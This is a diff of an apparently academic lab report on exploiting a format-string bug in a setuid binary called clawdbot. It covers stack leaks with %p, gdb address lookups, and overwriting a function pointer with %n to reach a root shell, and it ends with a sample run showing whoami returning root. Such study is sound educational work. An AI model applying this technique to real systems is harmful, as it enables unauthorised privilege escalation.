@@ -3,38 +3,22 @@
 Report of exploit.py
 Further commentary can be found in the script exploit.py
 
+!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!!TA DOLLARIA TA KANOUME \ ESCAPE!!
+
 //////////////////////Idea
 
 Taking advantage of variadic function printf being used as printf(message); (without specifying arguement type and size)
-
-int main(int argc, char \*_ argv) {
-if (argc != 2) {
-printf("Usage: %s <prompt>\n", argv[0]);
-return 1;
-}
-setresuid(0, 0, 0);
-char buffer[strlen(argv[1]) + 1];
-strcpy(buffer, argv[1]);
-char _ message = calloc(strlen(argv[1]) + 1337, sizeof(char));
-if (!message) {
-printf("Memory allocation failed\n");
-return 1;
-}
-sprintf(message, "Prompt received: %s!\n", argv[1]);
-printf(message);
-// I think I should remove the line below and will be safe. Will I?
-process();
-free(message);
-return 0;
-}
+we can achieve data exfiltration (read data from the stack we were not supposed to have read) and also write to any data pointrd to from the stack using %n.
+The goal is to make this global function pointer void (\*process)() = pretend_to_work; point to function all_your_base_are_belong_to_us so that when the program calls process() it will execute:
+execl("/bin/sh", "sh", NULL); which gives us a root shell because earlier the program executed setresuid(0,0,0);
 
 //////////////////////Workflow
 
-1. Exploit Layout and shellcode initialization
+1. Exploit Layout and Initial Thoughts
    Created a layout for exploit.py with placeholder values ....
-   Shellcode initialized with binary that executes /bin/sh and is derived from course's presentation slides.
+   We do not have much space to overwrite because the reading is bound checked, so we cannot induce a buffer overflow attack.
 
-2. Initially ran the program with different argv[1] inputs to get a vague idea on how the problem should be approached.
+   Initially ran the program with different argv[1] inputs to get a vague idea on how the problem should be approached.
    ->input a:
    bot@a33502ca4f23:/workdir$ clawdbot a
    Prompt received: a!
@@ -47,21 +31,55 @@ return 0;
    Prompt received: Prompt received: %s!
    .%s.%s!
    on the bottom 2 tests above i did come accross valid pointers that can be printed as strings of characters.
-   for example with input "%s":
-   Prompt received: ← literal part
-   Prompt received: %s! ← printed by %s from stack memory
-   !
-   with input "%s%s":
-   First %s printed:
-   Prompt received: %s!
-   Second %s printed:
-   %s.%s!
-   So the final output becomes:
-   Prompt received: Prompt received: %s!
-   .%s.%s!
 
-3.
+2. Determining the Address of the global variable process
+   could read assembly code
+   with clawdbot `perl -e 'print "%x."x10'` i can guess which prints look like .text addresses
+   gdb --args clawdbot
 
-4. i achieved data exfiltration (read data from the stack i was not supposed to have read)
+   (gdb) b main
+   Breakpoint 1 at 0x8049cb2
+   (gdb) b printf
+   Breakpoint 2 at 0x8049050
+
+   (gdb) p &all_your_base_are_belong_to_us
+   $1 = (<text variable, no debug info> *) 0x8049c6d <all_your_base_are_belong_to_us>
+   (gdb) p &pretend_to_work
+   $2 = (<text variable, no debug info> *) 0x804988d <pretend_to_work>
+   (gdb) p &process
+   $3 = (<data variable, no debug info> *) 0x804e044 <process>
+
+   bot@ab78d7288a14:/workdir$ clawdbot AAAA.%p.%p.%p.%p.%p.%p.%p.%p
+   Prompt received: AAAA.0x804bc53.0xffffd7b3.0xf7e2c600.0x41414141.0x2e70252e.0x252e7025.0x70252e70.0x2e70252e!
+
+   From A (0x41414141) appearing in the 4th position above I know that the format string offset is 4.
+   Using gbd I managed to get these 2 addresses (pointing to the code segment .text)
+   0x08049c6d all_your_base_are_belong_to_us
+   0x0804988d pretend_to_work
+   their offset is 0x3e0 (all_your_base_belongs_to_us is higher up as an address)
+
+   (gdb) run clawdbot AAAA.%p.%p.%p.%p
+   esp 0xffcc5518
+
+   I know the address of the process varible that a global variable on the .data section.
+
+   esp - all_yourbase
+
+
+   clawdbot '%4$d'
+
+
+3. i achieved data exfiltration (read data from the stack i was not supposed to have read)
 
 //////////////////////Exploit run:
+
+$ docker run --rm --privileged -v `pwd`/exploit.py:/exploit.py -it ethan42/clawdbot:latest bash
+bot@a214b2962a8b:~$ python3 /exploit.py > /tmp/payload
+bot@a214b2962a8b:~$ whoami
+bot
+bot@a214b2962a8b:~$ clawdbot `cat /tmp/payload`
+... [snip] ...
+
+# whoami
+
+root
